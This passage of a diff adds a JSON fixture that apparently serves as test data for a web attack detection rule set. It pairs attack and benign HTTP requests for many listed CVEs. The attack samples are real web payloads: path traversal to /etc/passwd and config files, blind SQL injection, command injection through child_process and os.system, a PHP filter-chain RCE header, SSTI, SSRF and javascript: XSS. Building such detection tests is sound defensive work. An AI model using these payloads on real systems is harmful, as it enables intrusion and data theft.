+    "method": "GET",
+    "target": "/api/user",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"api_token\":\"8f2a1c447d314b0e\",\"per_page\":20,\"cursor\":null}"
+   }
+  ]
+ },
+ "CVE-2026-0926": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/wp-admin/admin-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=prodigy-render-my-account-widget&nonce=dummy&parameters[template_name]=../../../../../../../../etc/passwd&parameters[default_path]=/"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/wp-admin/admin-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=prodigy-render-my-account-widget&nonce=a1&parameters[template_name]=my-account.php"
+   }
+  ]
+ },
+ "CVE-2025-59528": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/api/v1/node-load-method/customMCP",
+    "headers": {
+     "Content-Type": "application/json",
+     "x-request-from": "internal"
+    },
+    "body": "{\"loadMethod\":\"listActions\",\"inputs\":{\"mcpServerConfig\":\"({x:(function(){const cp=process.mainModule.require(\\\"child_process\\\");cp.execSync(\\\"curl inert\\\");return 1;})()})\"}}"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/api/v1/node-load-method/customMCP",
+    "headers": {
+     "Content-Type": "application/json"
+    },
+    "body": "{\"loadMethod\":\"listActions\",\"inputs\":{\"mcpServerConfig\":\"{\\\"command\\\":\\\"npx\\\",\\\"args\\\":[\\\"-y\\\",\\\"server\\\"]}\"}}"
+   }
+  ]
+ },
+ "CVE-2025-55749": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/webapps/xwiki/WEB-INF/xwiki.properties",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/webapps/xwiki/resources/uicomponents/search.js",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-49132": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/locales/locale.json?locale=..%2F..%2Fconfig&namespace=app",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/locales/locale.json?locale=en&namespace=app",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-4689": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-admin/admin-ajax.php?action=bsa_pro_get_ads&a_id=1'%20OR%201%3D1--",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-admin/admin-ajax.php?action=bsa_pro_get_ads&a_id=17",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-29306": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/images/index.html?id=%24%7B%40print_r%28%40system%28%22id%22%29%29%7D",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/images/index.html?id=42",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2025-28367": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/api/BetterImageGallery/imagehandler?path=../../../Web.Config",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/api/BetterImageGallery/imagehandler?path=%2Fdata%2Fsites%2F1%2Fmedia%2Fphoto.jpg",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2024-8911": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/wp-admin/admin-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=latepoint_route_call&route_name=customer_cabinet__change_password&params=password_reset_token%5bOR%5d%5b%20IS%20NULL%20or%20not%20(select%20sleep(8)))%20limit%201%3b--%20-%5d%3dinert%26password%3dinert&return_format=json"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/wp-admin/admin-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=latepoint_route_call&route_name=customer_cabinet__change_password&params=password%3Dabc%26password_confirmation%3Dabc"
+   }
+  ]
+ },
+ "CVE-2024-8181": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/api/v1/apikey?/api/v1/ping",
+    "headers": {
+     "Accept": "application/json, text/plain, */*",
+     "Referer": "https://patched.test/document-stores"
+    },
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/%41pi/v1/apikey?/api/v1/ping",
+    "headers": {
+     "Accept": "application/json, text/plain, */*",
+     "Referer": "https://patched.test/document-stores"
+    },
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/api/v1/apikey",
+    "headers": {},
+    "body": null
+   },
+   {
+    "method": "GET",
+    "target": "/api/v1/ping",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2024-38816": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/static/link/%2e%2e/etc/passwd",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/static/link/app.js",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2024-3408": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/dtale/test-filter/1?query=%40pd.core.frame.com.builtins.__import__(%27os%27).system(%27curl+test%27)&save=true",
+    "headers": {
+     "Cookie": "session=eyJsb2dnZWRfaW4iOnRydWUsInVzZXJuYW1lIjoibnVjbGVpIn0.aYJDsw.w3AZyplKpvDzuqV5CJIsYdRbKYg"
+    },
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/dtale/test-filter/1?query=price%20%3E%2010&save=true",
+    "headers": {
+     "Cookie": "session=abc"
+    },
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-6553": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/backup-backup/includes/backup-heart.php",
+    "headers": {
+     "Content-Dir": "php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP866.CSUNICODE|convert.iconv.CSISOLATIN5.ISO_6937-2|convert.iconv.CP950.UTF-16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.865.UTF16|convert.iconv.CP901.ISO6937|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.851.UTF-16|convert.iconv.L1.T.618BIT|convert.iconv.ISO-IR-103.850|convert.iconv.PT154.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.8859_3.UTF16|convert.iconv.863.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L4.UTF32|convert.iconv.CP1250.UCS-2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.JS.UNICODE|convert.iconv.L4.UCS2|convert.iconv.UCS-4LE.OSF05010001|convert.iconv.IBM912.UTF-16LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO88594.UTF16|convert.iconv.IBM5347.UCS4|convert.iconv.UTF32BE.MS936|convert.iconv.OSF00010004.T.61|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM869.UTF16|convert.iconv.L3.CSISO90|convert.iconv.R9.ISO6937|convert.iconv.OSF00010100.UHC|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP-AR.UTF16|convert.iconv.8859_4.BIG5HKSCS|convert.iconv.MSCP1361.UTF-32LE|convert.iconv.IBM932.UCS-2BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP869.UTF-32|convert.iconv.MACUK.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.IBM860.UTF16|convert.iconv.ISO-IR-143.ISO2022CNEXT|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.PT.UTF32|convert.iconv.KOI8-U.IBM-932|convert.iconv.SJIS.EUCJP-WIN|convert.iconv.L10.UCS4|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16|convert.iconv.WINDOWS-1258.UTF32LE|convert.iconv.ISIRI3342.ISO-IR-157|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.ISO2022KR.UTF16|convert.iconv.L6.UCS2|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2|convert.iconv.UTF-16LE.T.61-8BIT|convert.iconv.865.UCS-4LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.iconv.CP950.UTF16|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP861.UTF-16|convert.iconv.L4.GB13000|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.L6.UNICODE|convert.iconv.CP1282.ISO-IR-90|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP367.UTF-16|convert.iconv.CSIBM901.SHIFT_JISX0213|convert.iconv.UHC.CP1361|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM921.NAPLPS|convert.iconv.855.CP936|convert.iconv.IBM-932.UTF-8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.8859_3.UTF16|convert.iconv.863.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP1046.UTF16|convert.iconv.ISO6937.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CP1046.UTF32|convert.iconv.L6.UCS-2|convert.iconv.UTF-16LE.T.61-8BIT|convert.iconv.865.UCS-4LE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.MAC.UTF16|convert.iconv.L8.UTF16BE|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.CSIBM1161.UNICODE|convert.iconv.ISO-IR-156.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.INIS.UTF16|convert.iconv.CSIBM1133.IBM943|convert.iconv.IBM932.SHIFT_JISX0213|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.SE2.UTF-16|convert.iconv.CSIBM1161.IBM-932|convert.iconv.MS932.MS936|convert.iconv.BIG5.JOHAB|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=php://temp"
+    },
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/backup-backup/includes/backup-heart.php",
+    "headers": {
+     "Content-Dir": "/var/www/html/wp-content/backup-migration"
+    },
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-4634": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/media-library-assistant/includes/mla-stream-image.php?mla_stream_file=ftp://example.com/patrowl.svg",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-content/plugins/media-library-assistant/includes/mla-stream-image.php?mla_stream_file=%2Fwp-content%2Fuploads%2F2026%2Fphoto.pdf",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-3197": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-json/api/flutter_multi_vendor/product-categories?id=1%20AND%20(SELECT%201%20FROM%20(SELECT%20SLEEP(6))a)",
+    "headers": {
+     "Accept": "application/json"
+    },
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-json/api/flutter_multi_vendor/product-categories?id=42",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2023-24000": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/wp-json/wp/v2/gamipress-logs?trigger_type[]=test')%20AND%20(SELECT%201%20FROM%20(SELECT(SLEEP(6)))x)%20AND%20('a'='a",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/wp-json/wp/v2/gamipress-logs?trigger_type[]=gamipress_login&trigger_type[]=publish-post",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2021-32478": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "GET",
+    "target": "/mod/lti/auth.php?redirect_uri=javascript:alert('inert')",
+    "headers": {},
+    "body": null
+   }
+  ],
+  "normal": [
+   {
+    "method": "GET",
+    "target": "/mod/lti/auth.php?redirect_uri=https%3A%2F%2Ftool.example.com%2Flaunch",
+    "headers": {},
+    "body": null
+   }
+  ]
+ },
+ "CVE-2020-13640": {
+  "source": "CrowdSec Hub test sample",
+  "attack": [
+   {
+    "method": "POST",
+    "target": "/wp-content/plugins/wpdiscuz/utils/ajax/wpdiscuz-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=wpdLoadMoreComments&offset=1&orderBy=comment_date_gmt&order=, (SELECT CASE WHEN (ORD(SUBSTRING((SELECT user_login FROM wp_users LIMIT 0,1),1,1)) > 96) THEN 1 ELSE 1*(SELECT table_name FROM information_schema.tables) END)=1 ASC #&lastParentId=&postId=1"
+   }
+  ],
+  "normal": [
+   {
+    "method": "POST",
+    "target": "/wp-content/plugins/wpdiscuz/utils/ajax/wpdiscuz-ajax.php",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "action=wpdLoadMoreComments&offset=1&orderBy=comment_date_gmt&order=desc&postId=1"
+   }
+  ]
+ }
+}
